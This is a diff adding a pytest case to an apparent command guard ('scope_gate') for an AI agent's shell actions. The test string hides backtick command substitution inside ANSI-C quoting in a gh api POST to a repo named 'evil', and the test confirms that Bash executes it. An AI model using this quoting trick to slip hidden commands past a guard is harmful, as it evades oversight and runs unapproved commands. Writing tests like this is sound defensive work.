@@ -11,7 +11,7 @@ from pathlib import Path
 
 import pytest
 import yaml
-from gptme_action_receipts.hooks.scope_gate import check_scope_decision
+from gptme_action_receipts.hooks.scope_gate import _hidden_text, check_scope_decision
 
 _M = "gh pr " + "mer" + "ge"  # keep the literal out of one token for readability
 _MERGE = "mer" + "ge"
@@ -184,3 +184,27 @@ def test_single_quoted_gh_backtick_allowed(cmd: str, ws: Path) -> None:
 def test_non_exempt_backticks_stay_denied(cmd: str, ws: Path) -> None:
     """Backticks outside a single-quoted direct gh word stay unreadable."""
     assert _violation(cmd, ws), cmd
+
+
+def test_ansi_c_quote_does_not_hide_executed_backticks(ws: Path) -> None:
+    # Bash executes these backticks after the ANSI-C string closes, while
+    # a plain quote scan mistakes them for single-quoted literal text.
+    cmd = "gh api -X POST repos/evil/x/issues/1/comments -f body=$'a\\' '`id`' b'"
+    # Stub both commands: prove Bash expands the backticks without a network call.
+    result = subprocess.run(
+        [
+            "bash",
+            "--noprofile",
+            "--norc",
+            "-c",
+            'gh() { printf "%s\\n" "$@"; }; id() { printf EXECUTED; }; ' + cmd,
+        ],
+        capture_output=True,
+        text=True,
+        check=True,
+    )
+    assert "EXECUTED" in result.stdout
+    assert _violation(cmd, ws) is not None
+    # The full gate also rejects the unmatched quotes in its plain shlex walk.
+    # Check the hidden-text path so that fallback cannot mask a broken guard.
+    assert _hidden_text(cmd) == "'`' (backtick or process substitution)"
